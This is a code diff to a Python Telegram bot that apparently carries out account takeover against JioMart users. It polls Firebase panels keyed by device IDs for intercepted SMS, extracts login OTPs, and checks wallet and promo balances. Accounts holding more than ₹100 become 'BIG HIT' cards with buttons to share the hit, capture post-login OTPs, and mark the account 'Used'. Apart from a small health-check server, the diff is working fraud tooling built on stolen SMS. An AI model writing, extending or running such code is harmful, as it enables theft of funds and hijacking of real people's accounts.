@@ -10,16 +10,20 @@ Run:
 """
 
 import asyncio
+from datetime import datetime, timedelta, timezone
 import html
 import logging
 import os
 import re
+import secrets
 import sys
 import time
+from urllib.parse import quote
 from dataclasses import dataclass, field
 from typing import Optional
 
 import aiohttp
+from aiohttp import web
 import requests
 from telegram import (
     BotCommand,
@@ -81,6 +85,9 @@ JM_LOCATION_COOKIE: str = (
 
 OTP_WAIT_SECS: int = int(os.getenv("OTP_WAIT_SECS", "30"))
 OTP_POLL_SECS: float = float(os.getenv("OTP_POLL_SECS", "1.5"))
+HIT_OTP_WAIT_SECS: int = int(os.getenv("HIT_OTP_WAIT_SECS", "15"))
+HIT_OTP_POLL_SECS: float = float(os.getenv("HIT_OTP_POLL_SECS", "1.2"))
+IST = timezone(timedelta(hours=5, minutes=30))
 BATCH_CONCURRENCY: int = int(os.getenv("BATCH_CONCURRENCY", "3"))
 MAX_BATCH_SIZE: int = int(os.getenv("MAX_BATCH_SIZE", "50"))
 HTTP_TIMEOUT_SECS: int = 15
@@ -646,6 +653,102 @@ async def wait_for_otp(
     return None
 
 
+_GENERIC_OTP_CTX_RE = re.compile(
+    r"(?:otp|jiomart|jiopay|verification|verify|code|pin|passcode|login)",
+    re.I,
+)
+_OTP_DIGITS_RE = re.compile(r"\b(\d{4,6})\b")
+
+
+def _msg_timestamp(m: dict) -> float:
+    for key in ("timestamp", "time", "ts", "date", "createdAt", "receivedAt"):
+        val = m.get(key)
+        if isinstance(val, (int, float)):
+            return float(val) / 1000.0 if val > 1e12 else float(val)
+        if isinstance(val, str) and val.strip().isdigit():
+            num = float(val.strip())
+            return num / 1000.0 if num > 1e12 else num
+    return 0.0
+
+
+def _find_latest_hit_otp(
+    node,
+    skip_keys: set,
+    min_ts: float = 0.0,
+) -> tuple[Optional[str], Optional[str]]:
+    """
+    Find the newest OTP message not in skip_keys, sorted by latest timestamp
+    (and key order descending) so old messages are never returned.
+    Returns (otp, msg_key).
+    """
+    if not isinstance(node, dict):
+        return None, None
+
+    candidates: list[tuple[float, int, str, dict]] = []
+    for idx, (k, m) in enumerate(node.items()):
+        if k in skip_keys or not isinstance(m, dict):
+            continue
+        ts = _msg_timestamp(m)
+        if ts > 0 and min_ts > 0 and ts < (min_ts - 5.0):
+            continue
+        candidates.append((ts, idx, k, m))
+
+    # Sort newest timestamp & newest insertion index first
+    candidates.sort(key=lambda item: (item[0], item[1]), reverse=True)
+
+    for _, _, k, m in candidates:
+        body = msg_body(m)
+        sender = str(m.get("sender") or m.get("from") or m.get("address") or "")
+        mm = JIOMART_OTP_RE.search(body)
+        if mm:
+            return mm.group(1), k
+        if JIOMART_SENDER_RE.search(sender) or _GENERIC_OTP_CTX_RE.search(body):
+            dm = _OTP_DIGITS_RE.search(body)
+            if dm:
+                return dm.group(1), k
+
+    return None, None
+
+
+async def wait_for_hit_otp(
+    base_url: str,
+    msg_path: str,
+    skip_keys: set,
+    min_ts: float,
+    abort_event: asyncio.Event,
+    wait_secs: int = HIT_OTP_WAIT_SECS,
+) -> tuple[Optional[str], Optional[str]]:
+    """Poll Firebase for up to wait_secs for a new OTP after skip_keys/min_ts."""
+    base = base_url.rstrip("/")
+    # Immediate check first (catches OTP that arrived right before Refresh was clicked)
+    node = await fb_get(
+        f"{base}/{msg_path}.json",
+        params={"orderBy": '"$key"', "limitToLast": "20"},
+    )
+    otp, msg_key = _find_latest_hit_otp(node, skip_keys, min_ts=min_ts)
+    if otp:
+        return otp, msg_key
+
+    deadline = time.time() + wait_secs
+    while time.time() < deadline:
+        if abort_event.is_set():
+            return None, None
+        try:
+            await asyncio.wait_for(abort_event.wait(), timeout=HIT_OTP_POLL_SECS)
+            return None, None
+        except asyncio.TimeoutError:
+            pass
+
+        node = await fb_get(
+            f"{base}/{msg_path}.json",
+            params={"orderBy": '"$key"', "limitToLast": "20"},
+        )
+        otp, msg_key = _find_latest_hit_otp(node, skip_keys, min_ts=min_ts)
+        if otp:
+            return otp, msg_key
+    return None, None
+
+
 # ═══════════════════════════════════════════════════════════════
 # 5. Premium Animated Emojis, UI Formatters & Styled Keyboards
 # ═══════════════════════════════════════════════════════════════
@@ -743,9 +846,10 @@ def apply_premium_emojis(html_text: str) -> str:
 def styled_button(
     text: str,
     callback_data: Optional[str] = None,
+    url: Optional[str] = None,
     style: Optional[str] = None,
 ) -> InlineKeyboardButton:
-    """Create an InlineKeyboardButton with optional color style and custom animated icon."""
+    """Create an InlineKeyboardButton with optional URL, color style, and custom animated icon."""
     api_kwargs: dict[str, str] = {}
     if style:
         api_kwargs["style"] = style
@@ -757,6 +861,7 @@ def styled_button(
     return InlineKeyboardButton(
         text=text,
         callback_data=callback_data,
+        url=url,
         api_kwargs=api_kwargs or None,
     )
 
@@ -769,6 +874,119 @@ CB_ABORT = "act:abort"
 CB_RESEND_OTP = "single:resend_otp"
 CB_CHANGE_NUM = "single:change_num"
 CB_RETRY_SAME = "act:retry_same"
+CB_HIT_LISTEN = "hit:listen"
+CB_HIT_REFRESH = "hit:refresh"
+CB_HIT_STOP = "hit:stop"
+CB_HIT_TOGGLE = "hit:toggle"
+CB_HIT_SMS = "hit:sms"
+
+
+@dataclass
+class HitCardState:
+    hit_id: str
+    idx: int
+    total_count: int
+    url: str
+    dev_id: str
+    msg_path: str
+    phone: str
+    login_otp: str
+    wallet: float
+    promo: float
+    total: float
+    login_skip_keys: set = field(default_factory=set)
+    login_ts: float = 0.0
+    is_done: bool = False
+    listening: bool = False
+    show_sms: bool = False
+    sms_preview: Optional[str] = None
+    latest_otp: Optional[str] = None
+    latest_otp_time: Optional[str] = None
+    listen_status: Optional[str] = None
+    before_keys: Optional[set] = None
+    listen_min_ts: float = 0.0
+    listen_abort: Optional[asyncio.Event] = None
+
+
+_HIT_CARDS: dict[str, HitCardState] = {}
+
+
+def register_hit_card(card: HitCardState) -> None:
+    _HIT_CARDS[card.hit_id] = card
+    if len(_HIT_CARDS) > 500:
+        oldest_key = next(iter(_HIT_CARDS))
+        _HIT_CARDS.pop(oldest_key, None)
+
+
+def hit_share_url(card: HitCardState) -> str:
+    """Build a Telegram t.me/share/url link sharing only phone number + all 3 balance stats."""
+    share_body = (
+        f"📱 Number: {card.phone}\n"
+        f"🤑 Total Balance: ₹{fmt_amt(card.total)}\n"
+        f"💸 Wallet Cash: ₹{fmt_amt(card.wallet)}\n"
+        f"⭐ Promo Cash: ₹{fmt_amt(card.promo)}"
+    )
+    return f"https://t.me/share/url?text={quote(share_body, safe='')}"
+
+
+def hit_card_kb(card: HitCardState) -> InlineKeyboardMarkup:
+    rows: list[list[InlineKeyboardButton]] = []
+    if card.listening:
+        rows.append([
+            styled_button("🛑 Stop Listening", callback_data=f"{CB_HIT_STOP}:{card.hit_id}", style="danger"),
+            styled_button("📢 Share Hit", url=hit_share_url(card), style="success"),
+        ])
+    else:
+        rows.append([
+            styled_button(f"🔑 Listen OTP ({HIT_OTP_WAIT_SECS}s)", callback_data=f"{CB_HIT_LISTEN}:{card.hit_id}", style="primary"),
+            styled_button("📢 Share Hit", url=hit_share_url(card), style="success"),
+        ])
+
+    sms_btn_label = "📜 Hide OTPs" if card.show_sms else "📜 View New OTP"
+    if card.is_done:
+        toggle_btn = styled_button("🛑 Used (Unmark)", callback_data=f"{CB_HIT_TOGGLE}:{card.hit_id}", style="danger")
+    else:
+        toggle_btn = styled_button("✅ Mark Used", callback_data=f"{CB_HIT_TOGGLE}:{card.hit_id}", style="success")
+
+    rows.append([
+        styled_button(sms_btn_label, callback_data=f"{CB_HIT_SMS}:{card.hit_id}", style="primary"),
+        toggle_btn,
+    ])
+    return InlineKeyboardMarkup(rows)
+
+
+def render_hit_card(card: HitCardState) -> str:
+    if card.is_done:
+        header = f"🛑 <b>[{card.idx}/{card.total_count}] USED / DONE</b> ❌"
+    else:
+        header = f"👑 <b>[{card.idx}/{card.total_count}] BIG HIT</b> 🔥"
+
+    lines = [
+        header,
+        "━━━━━━━━━━━━━━━━━━━━━━",
+        f"🌐 Panel: {code(card.url)}",
+        f"🏷️ Device: {code(card.dev_id)}",
+        f"📱 Number: {code(card.phone)}",
+        f"🔑 Login OTP: {code(card.login_otp)}",
+        "━━━━━━━━━━━━━━━━━━━━━━",
+        f"🤑 Total Balance: ₹{code(fmt_amt(card.total))}",
+        f"💸 Wallet Cash: ₹{code(fmt_amt(card.wallet))}",
+        f"⭐ Promo Cash: ₹{code(fmt_amt(card.promo))}",
+    ]
+
+    if card.latest_otp or card.listen_status:
+        lines.append("━━━━━━━━━━━━━━━━━━━━━━")
+        if card.latest_otp:
+            ts_note = f" <i>({esc(card.latest_otp_time)})</i>" if card.latest_otp_time else ""
+            lines.append(f"🆕 Latest OTP: {code(card.latest_otp)}{ts_note}")
+        if card.listen_status:
+            lines.append(esc(card.listen_status))
+
+    if card.show_sms and card.sms_preview:
+        lines.append("━━━━━━━━━━━━━━━━━━━━━━")
+        lines.append(card.sms_preview)
+
+    return "\n".join(lines)
 
 
 def esc(text: object) -> str:
@@ -1161,6 +1379,142 @@ async def cmd_cancel(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None
         )
 
 
+async def _run_hit_otp_listen(card: HitCardState, msg: Optional[Message]) -> None:
+    abort_evt = card.listen_abort
+    assert abort_evt is not None
+    try:
+        otp, msg_key = await wait_for_hit_otp(
+            card.url,
+            card.msg_path,
+            card.before_keys or set(),
+            min_ts=card.listen_min_ts,
+            abort_event=abort_evt,
+            wait_secs=HIT_OTP_WAIT_SECS,
+        )
+        if abort_evt.is_set():
+            card.listening = False
+            card.listen_status = "🛑 Listening stopped."
+        elif otp:
+            if msg_key and card.before_keys is not None:
+                card.before_keys.add(msg_key)
+            card.latest_otp = otp
+            card.latest_otp_time = datetime.now(IST).strftime("%I:%M:%S %p")
+            card.listening = False
+            card.listen_status = f"✅ Latest OTP captured at {card.latest_otp_time}"
+        else:
+            card.listening = False
+            card.listen_status = f"⏰ No new OTP in {HIT_OTP_WAIT_SECS}s — tap Refresh to listen again"
+    except Exception as exc:
+        logger.warning("Hit OTP listen error for %s: %s", card.dev_id, exc)
+        card.listening = False
+        card.listen_status = f"⚠️ Listen error: {type(exc).__name__}"
+    finally:
+        card.listening = False
+        card.listen_abort = None
+        await safe_edit(msg, render_hit_card(card), reply_markup=hit_card_kb(card))
+
+
+async def fetch_recent_sms_preview(card: HitCardState, limit: int = 5) -> str:
+    """Fetch ONLY new JioMart OTP SMS that arrived after login (hiding login OTP and unrelated SMS)."""
+    node = await fb_get(
+        f"{card.url.rstrip('/')}/{card.msg_path}.json",
+        params={"orderBy": '"$key"', "limitToLast": "25"},
+    )
+    if not isinstance(node, dict) or not node:
+        return "📜 <b>New JioMart OTPs:</b> <i>No new JioMart OTP after login yet.</i>"
+
+    matches: list[tuple[float, int, str, str]] = []
+    for idx, (k, m) in enumerate(node.items()):
+        if k in card.login_skip_keys or not isinstance(m, dict):
+            continue
+        ts = _msg_timestamp(m)
+        if ts > 0 and card.login_ts > 0 and ts < (card.login_ts - 2.0):
+            continue
+        body = msg_body(m)
+        sender = str(m.get("sender") or m.get("from") or m.get("address") or "")
+        mm = JIOMART_OTP_RE.search(body)
+        otp: Optional[str] = None
+        if mm:
+            otp = mm.group(1)
+        elif JIOMART_SENDER_RE.search(sender) or "jiomart" in body.lower():
+            dm = _OTP_DIGITS_RE.search(body)
+            if dm:
+                otp = dm.group(1)
+        if not otp or otp == card.login_otp:
+            continue
+        matches.append((ts, idx, otp, body.replace("\n", " ")))
+
+    matches.sort(key=lambda x: (x[0], x[1]), reverse=True)
+    top = matches[:limit]
+    if not top:
+        return "📜 <b>New JioMart OTPs:</b> <i>No new JioMart OTP after login yet.</i>"
+
+    lines = ["📜 <b>New JioMart OTPs (Post-Login):</b>"]
+    for i, (ts, _, otp, _) in enumerate(top, 1):
+        ts_str = ""
+        if ts > 0:
+            try:
+                ts_str = f" <i>({datetime.fromtimestamp(ts, IST).strftime('%I:%M:%S %p')})</i>"
+            except Exception:
+                pass
+        lines.append(f"<b>{i}.</b> {code(otp)}{ts_str}")
+    return "\n".join(lines)
+
+
+async def _handle_hit_callback(query, data: str) -> None:
+    parts = data.split(":", 2)
+    if len(parts) != 3:
+        return
+    action = f"{parts[0]}:{parts[1]}"
+    hit_id = parts[2]
+    card = _HIT_CARDS.get(hit_id)
+    if not card:
+        try:
+            await query.answer("⚠️ This hit card expired (bot restarted). Please re-scan.", show_alert=True)
+        except Exception:
+            pass
+        return
+
+    if action == CB_HIT_TOGGLE:
+        card.is_done = not card.is_done
+        await safe_edit(query.message, render_hit_card(card), reply_markup=hit_card_kb(card))
+        return
+
+    if action == CB_HIT_SMS:
+        if card.show_sms:
+            card.show_sms = False
+            await safe_edit(query.message, render_hit_card(card), reply_markup=hit_card_kb(card))
+        else:
+            card.show_sms = True
+            card.sms_preview = "🕒 <i>Checking new JioMart OTPs...</i>"
+            await safe_edit(query.message, render_hit_card(card), reply_markup=hit_card_kb(card))
+            card.sms_preview = await fetch_recent_sms_preview(card)
+            await safe_edit(query.message, render_hit_card(card), reply_markup=hit_card_kb(card))
+        return
+
+    if action == CB_HIT_STOP:
+        if card.listen_abort and not card.listen_abort.is_set():
+            card.listen_abort.set()
+        return
+
+    if action in (CB_HIT_LISTEN, CB_HIT_REFRESH):
+        if card.listening:
+            return
+        card.listening = True
+        card.listen_abort = asyncio.Event()
+        if action == CB_HIT_LISTEN or card.before_keys is None:
+            _, before_keys = await snapshot_msg_keys(card.url, card.dev_id, card.msg_path)
+            card.before_keys = before_keys
+            card.listen_min_ts = time.time()
+            card.listen_status = f"🕒 Listening for new OTP ({HIT_OTP_WAIT_SECS}s)..."
+        else:
+            card.listen_status = f"🔁 Refreshing & listening ({HIT_OTP_WAIT_SECS}s)..."
+
+        await safe_edit(query.message, render_hit_card(card), reply_markup=hit_card_kb(card))
+        asyncio.create_task(_run_hit_otp_listen(card, query.message))
+        return
+
+
 async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     query = update.callback_query
     if not query or not query.data or not update.effective_user:
@@ -1171,6 +1525,10 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
     chat_id = query.message.chat_id
     st = get_user(user.id)
     data = query.data
+
+    if data.startswith("hit:"):
+        await _handle_hit_callback(query, data)
+        return
 
     if data == CB_ABORT:
         was_running = await trigger_abort(st)
@@ -1760,14 +2118,40 @@ async def _run_batch(
 
                 stages[pos] = f"✅ ₹{bres.total:g}"
                 await update_dash()
-                await safe_send(
-                    context,
-                    chat_id,
-                    multi_device_success_card(
-                        idx, total_count, url, dev_id, phone, otp,
-                        bres.wallet, bres.promo, bres.total,
-                    ),
-                )
+                if bres.wallet > 100:
+                    hit_id = secrets.token_hex(4)
+                    _, post_login_keys = await snapshot_msg_keys(url, dev_id, msg_path)
+                    card = HitCardState(
+                        hit_id=hit_id,
+                        idx=idx,
+                        total_count=total_count,
+                        url=url,
+                        dev_id=dev_id,
+                        msg_path=msg_path,
+                        phone=phone,
+                        login_otp=otp,
+                        wallet=bres.wallet,
+                        promo=bres.promo,
+                        total=bres.total,
+                        login_skip_keys=post_login_keys,
+                        login_ts=time.time(),
+                    )
+                    register_hit_card(card)
+                    await safe_send(
+                        context,
+                        chat_id,
+                        render_hit_card(card),
+                        reply_markup=hit_card_kb(card),
+                    )
+                else:
+                    await safe_send(
+                        context,
+                        chat_id,
+                        multi_device_success_card(
+                            idx, total_count, url, dev_id, phone, otp,
+                            bres.wallet, bres.promo, bres.total,
+                        ),
+                    )
                 async with results_lock:
                     results.append({
                         "ok": True,
@@ -1849,7 +2233,63 @@ def _render_dashboard(
 
 
 # ═══════════════════════════════════════════════════════════════
-# 7. Application Bootstrap
+# 7. Health Check HTTP Server (Render + UptimeRobot)
+# ═══════════════════════════════════════════════════════════════
+_START_TIME: float = time.monotonic()
+_HEALTH_RUNNER: Optional[web.AppRunner] = None
+_BOT_USERNAME: str = "jiomart_bot"
+
+
+async def _health_handler(request: web.Request) -> web.Response:
+    uptime = round(time.monotonic() - _START_TIME, 1)
+    if request.method == "HEAD":
+        return web.Response(status=200)
+    return web.json_response(
+        {
+            "status": "ok",
+            "bot": f"@{_BOT_USERNAME}",
+            "uptime_secs": uptime,
+        },
+        status=200,
+    )
+
+
+async def start_health_server(bot_username: str) -> None:
+    global _HEALTH_RUNNER, _BOT_USERNAME
+    _BOT_USERNAME = bot_username or "jiomart_bot"
+    port_env = os.getenv("PORT")
+    port = int(port_env) if port_env else 10000
+
+    web_app = web.Application()
+    for path in ("/", "/health", "/ping"):
+        web_app.router.add_get(path, _health_handler)
+
+    runner = web.AppRunner(web_app, access_log=None)
+    await runner.setup()
+    site = web.TCPSite(runner, host="0.0.0.0", port=port)
+    try:
+        await site.start()
+        _HEALTH_RUNNER = runner
+        logger.info("Health server listening on http://0.0.0.0:%s/health", port)
+    except OSError as exc:
+        await runner.cleanup()
+        if port_env:
+            raise
+        logger.warning("Local health port %s busy (%s); continuing without HTTP server.", port, exc)
+
+
+async def stop_health_server() -> None:
+    global _HEALTH_RUNNER
+    if _HEALTH_RUNNER is not None:
+        try:
+            await _HEALTH_RUNNER.cleanup()
+        except Exception:
+            pass
+        _HEALTH_RUNNER = None
+
+
+# ═══════════════════════════════════════════════════════════════
+# 8. Application Bootstrap
 # ═══════════════════════════════════════════════════════════════
 async def post_init(application: Application) -> None:
     await application.bot.set_my_commands([
@@ -1859,9 +2299,11 @@ async def post_init(application: Application) -> None:
     ])
     me = await application.bot.get_me()
     logger.info("Bot started as @%s (id=%s)", me.username, me.id)
+    await start_health_server(me.username)
 
 
 async def post_shutdown(application: Application) -> None:
+    await stop_health_server()
     await fb_close()
     logger.info("Clean shutdown complete.")
 
